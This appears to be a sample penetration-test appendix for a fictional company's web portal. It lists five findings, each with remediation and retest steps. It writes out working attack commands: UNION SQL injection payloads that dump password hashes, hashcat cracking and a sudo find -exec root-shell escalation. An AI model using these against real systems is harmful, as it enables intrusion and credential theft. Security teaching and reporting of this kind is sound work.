@@ -1,0 +1,139 @@
+<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Technical Appendix</title><meta name="author" content="Farhan Hussain"><link rel="stylesheet" href="style.css"><style>@page { @top-right { content: "SAMPLE  |  FICTIONAL TARGET"; } @bottom-left { content: "Technical appendix  |  Farhan Hussain  |  Sample, fictional target"; } }</style></head><body>
+<h1>Technical Appendix</h1><p class="sub">Website Security Review of the Acme Corp customer portal (fictional). Companion to the leadership report.</p>
+<div class="meta"><p><small>Prepared by</small>Farhan Hussain, Penetration Tester (CPENT)</p><p><small>Date</small>3 November 2026, testing 26 to 30 October 2026</p><p><small>Target</small>acme.corp, 10.10.11.42 (lab environment)</p><p><small>Approach</small>Black box, PTES-aligned, OWASP Top 10, CVSS v3.1</p></div>
+<div class="note">This appendix is for the development and IT teams. It gives the evidence, reproduction steps and fix examples behind each finding. The company, hosts, dates and credentials are fictional and all output below is sample output. Secrets are partly masked, as they would be in a real deliverable.</div>
+<h2>A. Scope and environment</h2>
+<dl class="v"><dt>In scope</dt><dd>acme.corp web application and host 10.10.11.42, TCP ports 22 and 80.</dd><dt>Out of scope</dt><dd>Denial of service, social engineering, third-party services.</dd><dt>Starting point</dt><dd>No credentials. Internet-level access only.</dd><dt>Tools</dt><dd>Nmap 7.94, curl 8.x, Burp Suite, SQLMap 1.8, Hashcat 6.2, OpenSSH client.</dd></dl>
+<h2>B. Attack timeline, 27 October 2026</h2>
+<table><tr><th>Time</th><th>Action</th><th>Result</th><th>Finding</th></tr><tr><td>10:04</td><td>Port and service scan</td><td>SSH on 22, nginx on 80</td><td>F-05</td></tr><tr><td>10:09</td><td>Read home page source</td><td>Comment pointing to /notes.txt</td><td>F-02</td></tr><tr><td>10:10</td><td>Fetch /notes.txt</td><td>Admin URL and credentials in clear text</td><td>F-02</td></tr><tr><td>10:12</td><td>Log in to /admin</td><td>Dashboard links to /export?id=</td><td></td></tr><tr><td>10:19</td><td>Send a single quote as id</td><td>Error 500 with a database message</td><td>F-05</td></tr><tr><td>10:26</td><td>Inject into the id parameter, without a session</td><td>All account rows returned, with password hashes</td><td>F-01</td></tr><tr><td>10:38</td><td>Crack the hashes offline</td><td>Password of deploy recovered</td><td>F-04</td></tr><tr><td>10:43</td><td>SSH as deploy, run sudo -l</td><td>find allowed as root without a password</td><td>F-03</td></tr><tr><td>10:46</td><td>sudo find with -exec</td><td>Root shell. Went no further, no data altered</td><td>F-03</td></tr></table>
+<p class="small">Findings F-01 and F-02 were reported by phone on the same day, before this document was written.</p>
+<h2>C. Reconnaissance</h2>
+<pre class="t"><b>$ nmap -sV -p- 10.10.11.42</b>
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
+80/tcp open  http    nginx 1.18.0 (Ubuntu)
+
+<b>$ curl -s http://acme.corp/ | head -3</b>
+&lt;title&gt;Acme Corp&lt;/title&gt;
+<mark>&lt;!-- TODO: remove /notes.txt before launch --&gt;</mark></pre>
+<h2>D. Findings in detail</h2>
+<section class="f crit"><h3>F-01 SQL injection in /export?id <span class="tag">CRITICAL 9.8</span></h3>
+<dl class="v"><dt>Vector</dt><dd>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</dd><dt>Reference</dt><dd>OWASP A05:2025 Injection (A03:2021), CWE-89, together with CWE-306 missing authentication</dd><dt>Affected</dt><dd>GET /export, parameter id, joined into a SELECT as text. The dashboard asks for a login, the export page itself does not.</dd></dl>
+<p><b>Reproduce.</b> 1) Request <code>/export?id=1</code>: one report. 2) Add a quote and a tautology: all reports. 3) Use UNION to read another table. 4) Confirm with SQLMap. None of the requests needs a session.</p>
+<pre class="t"><b>$ curl -s "http://acme.corp/export?id=1"</b>
+id | title            | owner
+ 1 | Q3 sales summary | mira
+
+<b>$ curl -s "http://acme.corp/export?id=0%27%20UNION%20SELECT%20id,user,hash%20FROM%20users--%20-"</b>
+id | title            | owner
+ 1 | admin            | <mark>4ece57a6...[masked]</mark>
+ 2 | deploy           | <mark>4ca7c5c2...[masked]</mark>
+ 3 | mira             | <mark>91d0b3fe...[masked]</mark>
+
+<b>$ curl -s "http://acme.corp/export?id=0%27%20UNION%20SELECT%201,privilege_type,@@secure_file_priv
+    %20FROM%20information_schema.user_privileges%20WHERE%20privilege_type=%27FILE%27--%20-"</b>
+id | title            | owner
+ 1 | <mark>FILE</mark>             |
+
+<b>$ sqlmap -u "http://acme.corp/export?id=1" --batch --dbs</b>
+Parameter: id (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 3 columns
+available databases [2]:
+[*] acme
+[*] information_schema</pre>
+<p><b>Why High for integrity and availability.</b> The page's database account holds the FILE privilege, and <code>secure_file_priv</code> is empty, so the same request can write new files to any folder the database may write to (<code>INTO OUTFILE</code>). We read the setting and did not write anything.</p>
+<p><b>Fix.</b> Use parameterised queries, validate the type, require a session, and give the page a database account that can only read what it needs, without FILE.</p>
+<pre># before
+cur.execute("SELECT id, title, owner FROM reports WHERE id = '" + rid + "'")
+
+# after
+@app.get("/export")
+@login_required
+def export():
+    rid = request.args.get("id", type=int)
+    if rid is None: abort(400)
+    cur.execute("SELECT id, title, owner FROM reports WHERE id = %s", (rid,))
+
+-- least privilege: an account of its own, with one table
+CREATE USER 'export_ro'@'localhost' IDENTIFIED BY '[from the vault]';
+GRANT SELECT (id, title, owner) ON acme.reports TO 'export_ro'@'localhost';</pre>
+<p><b>Retest.</b> Without a session the page answers 401 or sends the visitor to the login. With one, the same request returns 400 and never other rows. SQLMap reports the parameter as not injectable. <code>export_ro</code> cannot read the users table.</p></section>
+
+<section class="f high"><h3>F-02 Credentials in a public file <span class="tag">HIGH 7.5</span></h3>
+<dl class="v"><dt>Vector</dt><dd>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</dd><dt>Reference</dt><dd>CWE-538 Insertion of sensitive information into externally accessible file</dd><dt>Affected</dt><dd>GET /notes.txt, and the comment in the home page that points to it</dd></dl>
+<pre class="t"><b>$ curl -s http://acme.corp/notes.txt</b>
+admin panel: /admin
+login: admin / <mark>[masked]</mark>
+
+<b>$ curl -s -o /dev/null -w "%{http_code} %{redirect_url}\n" -d "user=admin&amp;pass=[masked]" http://acme.corp/admin/login</b>
+302 http://acme.corp/admin</pre>
+<p><b>Fix.</b> Delete the file and the comment, rotate the password, purge both from backups and caches. Search the access log for earlier visits: <code>grep "GET /notes.txt" /var/log/nginx/access.log*</code>. Add a secret scan such as Gitleaks to the release pipeline and block deploys on a hit.</p>
+<p><b>Retest.</b> The URL returns 404 and the old password fails.</p></section>
+
+<section class="f high"><h3>F-03 Over-permissive sudo rule <span class="tag">HIGH 7.8</span></h3>
+<dl class="v"><dt>Vector</dt><dd>CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</dd><dt>Reference</dt><dd>CWE-269 Improper privilege management. See GTFOBins: find.</dd><dt>Affected</dt><dd>/etc/sudoers.d/deploy on 10.10.11.42</dd></dl>
+<pre class="t"><b>deploy@acme:~$ sudo -l</b>
+User deploy may run the following commands on acme:
+    <mark>(root) NOPASSWD: /usr/bin/find</mark>
+
+<b>deploy@acme:~$ sudo find . -exec /bin/sh \; -quit</b>
+<b># id</b>
+uid=0(root) gid=0(root) groups=0(root)</pre>
+<p><b>Fix.</b> Remove the rule. If the account needs one task, give it one fixed, root-owned script.</p>
+<pre># /etc/sudoers.d/deploy (validate with: visudo -cf /etc/sudoers.d/deploy)
+# the empty quotes mean: no arguments allowed
+deploy ALL=(root) NOPASSWD: /usr/local/bin/deploy-release.sh ""
+# script owned by root:root, mode 0755, in a folder deploy cannot write to</pre>
+<p><b>Retest.</b> <code>sudo -l</code> lists only the script, and <code>sudo find</code> is refused.</p></section>
+
+<section class="f med"><h3>F-04 Unsalted MD5 password hashes <span class="tag">MEDIUM 5.9</span></h3>
+<dl class="v"><dt>Vector</dt><dd>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N</dd><dt>Reference</dt><dd>OWASP A04:2025 Cryptographic failures (A02:2021), CWE-916</dd><dt>Affected</dt><dd>acme.users, column hash. The password of deploy was also valid for SSH.</dd></dl>
+<pre class="t"><b>$ hashcat -m 0 -a 0 hashes.txt rockyou.txt</b>
+Status...........: Exhausted
+Recovered........: 1/3 (33.33%) Digests
+
+<b>$ hashcat -m 0 hashes.txt --show</b>
+4ca7c5c2...[masked]:<mark>l********3</mark></pre>
+<p style="break-after:avoid"><b>Fix.</b> Store passwords with a slow, salted algorithm and upgrade existing hashes the next time each user logs in.</p>
+<pre>from argon2 import PasswordHasher
+from argon2.exceptions import VerifyMismatchError
+ph = PasswordHasher()                       # Argon2id defaults
+try:
+    ph.verify(stored, attempt)              # raises on mismatch
+    if ph.check_needs_rehash(stored): save(ph.hash(attempt))
+except VerifyMismatchError:
+    deny()
+# migration: on login, verify the old MD5 once, then store the Argon2id hash.
+# Force a reset for accounts that do not log in within 30 days, then drop the MD5 column.</pre>
+<p><b>Retest.</b> No MD5 values remain in the users table, and a cracking attempt on a test hash does not finish in a realistic time. SSH refuses passwords for deploy.</p></section>
+
+<section class="f low"><h3>F-05 Verbose banners and error messages <span class="tag">LOW 3.7</span></h3>
+<dl class="v"><dt>Vector</dt><dd>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:N/A:N</dd><dt>Reference</dt><dd>Error messages: CWE-209, OWASP A10:2025 Mishandling of exceptional conditions (A04:2021). Version banner: OWASP A02:2025 Security misconfiguration (A05:2021)</dd><dt>Affected</dt><dd>All responses from nginx, error pages of the application</dd></dl>
+<pre class="t"><b>$ curl -si "http://acme.corp/export?id=%27"</b>
+HTTP/1.1 500 INTERNAL SERVER ERROR
+Server: <mark>nginx/1.18.0 (Ubuntu)</mark>
+Content-Type: text/html; charset=utf-8
+
+File "<mark>/srv/portal/app.py</mark>", line 88, in export
+ProgrammingError: (1064, "You have an error in your SQL syntax; ...")</pre>
+<p><b>Fix.</b> Hide the version, replace error pages at the proxy, and turn debug output off in the application. Keep the details in a log.</p>
+<pre># nginx
+server_tokens off;
+proxy_intercept_errors on;
+error_page 500 502 503 504 /50x.html;       # generic page, no stack trace
+location = /50x.html { root /srv/portal/static; internal; }</pre>
+<p><b>Retest.</b> Response headers and error pages show no versions, file paths or stack traces.</p></section>
+
+<h2>E. Hardening checklist beyond the five findings</h2>
+<ul><li>Turn on HTTPS only, with HSTS, and redirect port 80.</li><li>Add security headers: <code>Content-Security-Policy</code>, <code>X-Content-Type-Options: nosniff</code>, <code>Referrer-Policy</code>, <code>Permissions-Policy</code>.</li><li>Protect /admin with a second factor and an allow-list of source addresses where possible.</li><li>Rate-limit logins and report exports, and alert on repeated failures.</li><li>Disable SSH password logins for staff and use keys with a short list of allowed users.</li><li>Keep one owner for each secret, store secrets in a vault, and rotate them on staff changes.</li><li>Log administrator actions and database errors to a place the web server cannot edit.</li></ul>
+<h2>F. Fix and retest record</h2>
+<table style="break-inside:avoid"><tr><th>ID</th><th>Owner, date</th><th>Retest action</th><th>Pass condition</th><th>Result</th></tr><tr><td class="n">F-01</td><td>Development lead, 5 Nov 2026</td><td>Replay the UNION request with and without a session, two variations, then SQLMap with the same options</td><td>400 or 401. Not injectable</td><td class="n">Pending</td></tr><tr><td class="n">F-02</td><td>IT operations lead, 4 Nov 2026</td><td>Request /notes.txt. Try the old admin password</td><td>404. Login fails</td><td class="n">Pending</td></tr><tr><td class="n">F-03</td><td>IT operations lead, 10 Nov 2026</td><td>Run sudo -l as deploy. Try sudo find</td><td>Only the approved script. find refused</td><td class="n">Pending</td></tr><tr><td class="n">F-04</td><td>Development lead, 3 Dec 2026</td><td>Query the users table. Try to crack a test hash</td><td>No MD5 values. Not recoverable in practice</td><td class="n">Pending</td></tr><tr><td class="n">F-05</td><td>IT operations lead, 18 Dec 2026</td><td>Trigger an error page. Inspect headers</td><td>No versions, paths or stack traces</td><td class="n">Pending</td></tr></table>
+<p>Retest planned for 11 January 2027. "Pending" becomes "Closed", "Partly fixed" or "Open", each with the date and the output that proves it.</p>
+<h2>G. Severity and scoring</h2>
+<table><tr><th>Rating</th><th>CVSS v3.1</th><th>Suggested fix time</th></tr><tr><td><span class="tag crit">CRITICAL</span></td><td>9.0 to 10.0</td><td>Immediately</td></tr><tr><td><span class="tag high">HIGH</span></td><td>7.0 to 8.9</td><td>Within 7 days</td></tr><tr><td><span class="tag med">MEDIUM</span></td><td>4.0 to 6.9</td><td>Within 30 days</td></tr><tr><td><span class="tag low">LOW</span></td><td>0.1 to 3.9</td><td>Within 60 days</td></tr></table>
+<p>Scores use the CVSS v3.1 base metrics. Real engagements also weigh business context, such as how sensitive the data is and how exposed the system is, and note that in the leadership report.</p>
+<h2>H. References</h2>
+<ul><li>OWASP Top 10 (2025) and the OWASP Cheat Sheet Series: SQL injection prevention, password storage.</li><li>CWE-89, CWE-306, CWE-538, CWE-269, CWE-916, CWE-209 (MITRE).</li><li>PTES, the Penetration Testing Execution Standard.</li><li>FIRST CVSS v3.1 specification. GTFOBins (find).</li></ul>
+<div class="note">Everything in this appendix is fictional and was built from lab practice. Real engagements add annotated screenshots, full request and response captures, and a signed scope with rules of engagement.</div>
+</body></html>
